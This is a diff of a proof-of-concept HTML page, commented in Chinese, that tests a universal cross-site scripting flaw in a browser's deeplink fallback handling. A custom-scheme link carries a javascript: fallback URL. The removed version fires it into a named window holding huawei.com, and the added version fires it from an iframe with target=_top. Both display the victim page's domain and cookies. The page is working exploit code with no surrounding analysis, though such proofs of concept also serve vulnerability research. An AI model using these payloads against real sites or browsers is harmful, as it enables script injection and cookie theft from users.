@@ -1,11 +1,14 @@
-<h3>UXSS升级验证 — 命名窗口投递（受害页: huawei.com）</h3>
-<!-- 第一步：以命名窗口打开华为官网（必须先完成加载） -->
-<button onclick="window.open('https://www.huawei.com/cn/','victim')">
-  Step1: 打开华为官网(命名窗口victim)
-</button>
-<br><br>
-<!-- 第二步：向该命名窗口投递deeplink，fallback的javascript:将在华为页面执行 -->
-<a target="victim"
-   href="zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('UXSS-pwned:'+document.domain+'|cookie:'+document.cookie);end">
-  Step2: 点击投递payload到华为窗口
-</a>
+<!DOCTYPE html>
+<html>
+<body>
+<h3>变体1：iframe内 target=_top 触发fallback（UXSS机制验证）</h3>
+<p>iframe模拟受信页面嵌入的第三方内容（广告/评论/组件）。点击iframe内链接：</p>
+<iframe id="f" style="width:420px;height:160px;border:2px solid red"></iframe>
+<script>
+  var deep = "zzqx9k://gift#want;S.browser_fallback_url=javascript:alert('TOP:'+location.host+'|ck:'+document.cookie);end";
+  document.getElementById('f').srcdoc =
+    "<body style='background:#ffe'>第三方iframe：<a href=\"" + deep +
+    "\" target=\"_top\" style=\"font-size:22px\">点我 → _top</a></body>";
+</script>
+</body>
+</html>
